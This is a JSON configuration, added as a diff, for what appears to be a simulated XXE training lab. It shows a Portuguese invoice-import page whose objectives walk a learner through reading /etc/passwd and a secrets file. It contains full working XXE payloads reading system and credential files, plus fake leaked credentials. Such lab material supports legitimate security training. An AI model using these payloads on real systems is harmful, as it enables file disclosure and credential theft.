@@ -1,0 +1,81 @@
+{
+  "schema_version": 1,
+  "site": {
+    "hostname": "importador.weblab.test",
+    "title": "Importador XXE WebLab",
+    "entry_path": "/importar",
+    "services": [
+      { "port": 80, "proto": "tcp", "service": "http", "state": "open", "banner": "nginx - Importador WebLab" },
+      { "port": 443, "proto": "tcp", "service": "https", "state": "open", "banner": "TLS 1.3 - Importador WebLab" },
+      { "port": 8080, "proto": "tcp", "service": "http-alt", "state": "filtered", "banner": "parser XML interno (Spring)" }
+    ],
+    "initial_state": {
+      "tables": {
+        "notas": [
+          { "id": "n1", "produto": "Teclado mecanico", "valor": "320,00" }
+        ]
+      },
+      "sessions": {}
+    }
+  },
+  "routes": [
+    {
+      "method": "GET",
+      "path": "/importar",
+      "handler": [
+        { "op": "respond", "status": 200, "template": "importar_form" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/importar",
+      "match": { "body": { "xml": "<?xml version=\"1.0\"?><!DOCTYPE nota [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><nota><item>&xxe;</item></nota>" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "vazou_passwd" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/importar",
+      "match": { "body": { "xml": "<?xml version=\"1.0\"?><!DOCTYPE nota [<!ENTITY xxe SYSTEM \"file:///opt/importador/config/secrets.env\">]><nota><item>&xxe;</item></nota>" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "vazou_secret" }
+      ]
+    },
+    {
+      "method": "POST",
+      "path": "/importar",
+      "handler": [
+        { "op": "respond", "status": 200, "template": "importado" }
+      ]
+    }
+  ],
+  "templates": {
+    "importar_form": "<main><h1>Importador de notas</h1><p>Cole o XML da nota fiscal abaixo. O sistema le o conteudo e cadastra a nota.</p><form method=\"POST\" action=\"/importar\"><label>XML da nota<textarea name=\"xml\">&lt;nota&gt;&lt;produto&gt;Mouse&lt;/produto&gt;&lt;valor&gt;89,90&lt;/valor&gt;&lt;/nota&gt;</textarea></label><button type=\"submit\">Importar</button></form></main>",
+    "importado": "<main><h1>Nota importada com sucesso</h1><p>O parser processou o XML enviado e cadastrou a nota.</p><p>Conteudo recebido:</p><pre>{{body.xml}}</pre><p><a href=\"/importar\">Importar outra</a></p></main>",
+    "vazou_passwd": "<main><h1>Nota importada com sucesso</h1><p>O parser resolveu a entidade externa e o valor do arquivo apareceu no corpo da nota:</p><pre>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nimportador:x:1000:1000:Servico Importador:/opt/importador:/usr/sbin/nologin</pre><p><a href=\"/importar\">Importar outra</a></p></main>",
+    "vazou_secret": "<main><h1>Nota importada com sucesso</h1><p>O parser resolveu a entidade externa e o arquivo de configuracao do servico vazou na resposta:</p><pre>IMPORTADOR_DB_URL=postgres://importador:tr0ca-isso@db:5432/importador\nIMPORTADOR_API_KEY=sk_live_effront_2f9a1c7b3d\nIMPORTADOR_JWT_SECRET=c0f4e-xxe-weblab-segredo</pre><p><a href=\"/importar\">Importar outra</a></p></main>"
+  },
+  "objectives": [
+    {
+      "id": "xxe-ler-passwd",
+      "kind": "request",
+      "title": "Leia /etc/passwd via XXE",
+      "description": "O importador processa o XML com um parser que resolve entidades externas. Declare um DOCTYPE com uma ENTITY externa apontando para o arquivo local e referencie a entidade no corpo da nota. Envie no campo XML:  <?xml version=\"1.0\"?><!DOCTYPE nota [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><nota><item>&xxe;</item></nota>  e a resposta devolve o conteudo de /etc/passwd no lugar do item.",
+      "assert": { "method": "POST", "status": 200, "body_includes": "root:x:0:0" },
+      "vuln_state": "open"
+    },
+    {
+      "id": "xxe-ler-segredo",
+      "kind": "request",
+      "title": "Exfiltre o arquivo de segredos via XXE",
+      "description": "Reaproveite a mesma falha para ler um arquivo sensivel do servico. Aponte a ENTITY externa para o arquivo de configuracao do importador. Envie no campo XML:  <?xml version=\"1.0\"?><!DOCTYPE nota [<!ENTITY xxe SYSTEM \"file:///opt/importador/config/secrets.env\">]><nota><item>&xxe;</item></nota>  e a resposta vaza as chaves do servico, incluindo a IMPORTADOR_API_KEY.",
+      "assert": { "method": "POST", "status": 200, "body_includes": "sk_live_effront_2f9a1c7b3d" },
+      "vuln_state": "open"
+    }
+  ],
+  "i18n": {
+    "runner.title": "Importador XXE WebLab",
+    "runner.address_label": "Endereco"
+  }
+}
